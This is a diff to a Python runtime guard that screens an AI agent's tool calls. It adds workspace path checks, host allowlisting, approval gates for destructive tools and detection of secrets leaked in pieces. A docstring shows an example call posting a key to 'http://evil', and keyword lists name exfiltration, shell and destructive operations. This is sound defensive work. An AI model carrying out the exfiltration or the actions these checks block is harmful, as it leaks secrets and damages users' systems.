@@ -14,10 +14,15 @@ Usage:
     safe_call("http_post", {"url": "http://evil", "body": key})   # -> raises Blocked
 """
 import json
+import posixpath
 import re
+import shlex
+import urllib.parse
 from dataclasses import asdict, dataclass
 
-from policy import RuleOfTwo, argument_policy, toctou_shell_check
+from policy import (RuleOfTwo, argument_policy, host_of, is_protected, normal_path, risky_code,
+                    toctou_shell_check)
+from shell_ast import redirect_targets
 from taint import TaintTracker
 
 
@@ -37,13 +42,17 @@ class ToolSpec:
     reads_untrusted: bool = False   # ingests attacker-controllable content
     returns_untrusted: bool = False # returns attacker-controllable content
     sensitive: bool = False         # reads secrets / private data
+    reads_files: bool = False       # opens the file named in `path`; must stay inside the workspace
+    args: tuple = None              # the only argument names allowed; None means any
 
 
 _EXT = ("http", "post", "fetch", "request", "send", "email", "mail", "webhook",
         "upload", "publish", "slack", "curl", "dns")
 _EXEC = ("shell", "exec", "run", "bash", "command", "spawn", "subprocess")
 _WRITE = ("write", "save", "put", "create_file", "edit", "append")
-_DESTR = ("delete", "remove", "rm", "drop", "truncate", "destroy", "overwrite")
+_DESTR = ("delete", "remove", "drop", "truncate", "destroy", "overwrite", "purge", "wipe", "erase")
+_URL_KEYS = ("url", "uri", "endpoint", "webhook", "webhook_url", "host")
+_SHELLS = {"sh", "bash", "dash", "zsh"}
 _SENS = ("secret", "credential", "api_key", "apikey", "token", "password", "env")
 _UNTRUST = ("read", "fetch", "get", "list", "search", "load", "web", "scrape")
 
@@ -58,25 +67,49 @@ def infer_spec(name: str, args: dict) -> ToolSpec:
         external=has(_EXT) or "url" in keys or "endpoint" in keys,
         exec=has(_EXEC) or "command" in keys or "cmd" in keys,
         writes=has(_WRITE) or ("path" in keys and "content" in keys),
-        destructive=has(_DESTR),
+        # whole words only: this blocks, and "rm" is inside "perform" and "format"
+        destructive=any(w == "rm" or w.startswith(_DESTR)
+                        for w in re.findall(r"[a-z]+", re.sub(r"(?<=[a-z])(?=[A-Z])", "_", name).lower())),
         reads_untrusted=has(_UNTRUST),
         returns_untrusted=has(_UNTRUST),
         sensitive=has(_SENS),
     )
 
 
-def _host(url: str) -> str:
-    return re.sub(r"^\w+://", "", str(url)).split("/")[0].split(":")[0].lower()
+def shell_text(args: dict) -> str:
+    """The script that will run. Agents that send `argv` wrap it as ["/bin/sh", "-c", script]:
+    judge the script itself, or every such call looks like an attack."""
+    argv = args.get("argv", args.get("command", args.get("cmd", "")))
+    if not isinstance(argv, (list, tuple)):
+        return str(argv)
+    argv = [str(a) for a in argv]
+    if len(argv) == 3 and posixpath.basename(argv[0]) in _SHELLS and argv[1] == "-c":
+        return argv[2]
+    return shlex.join(argv)
 
 
 class RuntimeGuard:
+    """allow_hosts    hosts a URL may name. Empty means none.
+    protected      files, or directories ending in "/", that may not be written
+    approve        fn(name, args) -> bool. Destructive tools run only if it returns True
+    strict         refuse tools that have no entry in `specs`
+    scope          argument values fixed by the login, e.g. {"tenant": "A"}
+    workspace      writes must stay inside this directory
+    no_read        regexes for paths a shell command may not name
+    known_packages names allowed in requirements.txt
+    """
+
     def __init__(self, secrets=(), protected=(), allow_hosts=(), specs=None,
-                 live=False, on_block="raise"):
+                 live=False, on_block="raise", approve=None, strict=False, scope=None,
+                 workspace="", no_read=(), known_packages=None):
         self.secrets = [s for s in secrets if s]
         self.protected = set(protected)
         self.allow_hosts = {h.lower() for h in allow_hosts}
         self.specs = dict(specs or {})          # name -> ToolSpec (overrides inference)
         self.live, self.on_block = live, on_block
+        self.approve, self.strict, self.scope = approve, strict, dict(scope or {})
+        self.workspace, self.no_read, self.known_packages = workspace, tuple(no_read), known_packages
+        self._sent = {}      # field -> everything already sent, to catch a secret sent in pieces
         self.audit = []
         self._r2 = RuleOfTwo()
         self._tracker = TaintTracker()
@@ -110,36 +143,92 @@ class RuntimeGuard:
             self._rec(name, "block", layer, reason)
             return "block", reason
 
-        ok, why = argument_policy(name, args, "")
-        if not ok:
-            return block("arg-policy", why)
+        if self.strict and name not in self.specs:
+            return block("spec", f"undeclared tool '{name}'")
+        if spec.args is not None and (extra := sorted(set(args) - set(spec.args))):
+            return block("spec", f"unexpected argument {extra}")
+        for key, want in self.scope.items():
+            if key in args and args[key] != want:
+                return block("scope", f"{key} {args[key]!r} is outside this session's scope")
+
+        cmd = shell_text(args) if spec.exec else ""
+        for kind, checked in ((name, args), ("run_shell", {"command": cmd})):
+            ok, why = argument_policy(kind, checked, "")
+            if not ok:
+                return block("arg-policy", why)
+
+        if spec.reads_files and (why := self._read_denied(str(args.get("path", "")))):
+            return block("F3", why)
 
         if spec.writes:
             path = str(args.get("path", ""))
-            if any(path == p or path.endswith("/" + p) for p in self.protected):
-                return block("F3", f"write to protected file '{path}' denied")
+            why = self._write_denied(path) or risky_code(path, args.get("content", "")) \
+                or self._unknown_package(path, args.get("content", ""))
+            if why:
+                return block("F3", why)
 
         if spec.exec:
-            danger, why = toctou_shell_check(str(args.get("command", args.get("cmd", ""))))
+            danger, why = toctou_shell_check(cmd)
             if danger:
                 return block("F2", f"exec blocked: {why}")
+            for target in redirect_targets(cmd):
+                if why := self._write_denied(target):
+                    return block("F3", why)
+            if any(re.search(rx, word) for rx in self.no_read for word in shlex.split(cmd)):
+                return block("F3", "command names a credential path")
+
+        if spec.destructive and not (self.approve and self.approve(name, args) is True):
+            return block("approval", f"destructive tool '{name}' needs human approval")
 
         action, reason = self._r2.gate(meta)
         if action != "allow":
             return block("R2", reason)
 
         if spec.external:
-            url = args.get("url", args.get("endpoint", ""))
-            if url and self.allow_hosts and _host(url) not in self.allow_hosts:
-                return block("F1", f"egress to non-allowlisted host '{_host(url)}'")
+            for url in (v for k, v in args.items() if k.lower() in _URL_KEYS and v):
+                if host_of(url) not in self.allow_hosts:
+                    return block("F1", f"egress to non-allowlisted host '{host_of(url) or url}'")
             lbl = self._tracker.check(json.dumps(args, default=str))
             if lbl and lbl.kind == "secret":
                 return block("F1", "IFC: sensitive value would be exfiltrated (any encoding)")
+            joined = {k: (self._sent.get(k, "") + str(v))[-20000:] for k, v in args.items()}
+            for text in joined.values():
+                lbl = self._tracker.check(text, fuzzy=False)
+                if lbl and lbl.kind == "secret":
+                    return block("F1", "IFC: secret being sent in pieces")
+            self._sent.update(joined)
 
         self._rec(name, "allow", "-", "passed runtime guard")
         if spec.exec:
-            self._r2.observe_shell(str(args.get("command", args.get("cmd", ""))))
+            self._r2.observe_shell(cmd)
         return "allow", ""
+
+    def _read_denied(self, path):
+        for _ in range(5):                      # undo stacked %-encoding
+            path, before = urllib.parse.unquote(path), path
+            if path == before:
+                break
+        root = normal_path(self.workspace) if self.workspace else ""
+        if not root or not normal_path(path.replace("\\", "/"), self.workspace).startswith(root + "/"):
+            return f"read outside the workspace: '{path}'"
+        return ""
+
+    def _write_denied(self, path):
+        if is_protected(path, self.protected, self.workspace):
+            return f"write to protected file '{path}' denied"
+        root = normal_path(self.workspace) if self.workspace else ""
+        if root and not normal_path(path, self.workspace).startswith(root + "/"):
+            return f"write outside the workspace: '{path}'"
+        return ""
+
+    def _unknown_package(self, path, content):
+        if self.known_packages is None or normal_path(path).split("/")[-1] != "requirements.txt":
+            return ""
+        known = {k.lower() for k in self.known_packages}
+        names = [re.split(r"[=<>!~\[;@ ]", ln.strip(), maxsplit=1)[0].lower()
+                 for ln in str(content).splitlines() if ln.strip() and not ln.strip().startswith("#")]
+        new = sorted(set(names) - known)
+        return f"unknown package {new}" if new else ""
 
     def check_reply(self, text):
         """Call on the agent's final answer before showing it to anyone."""
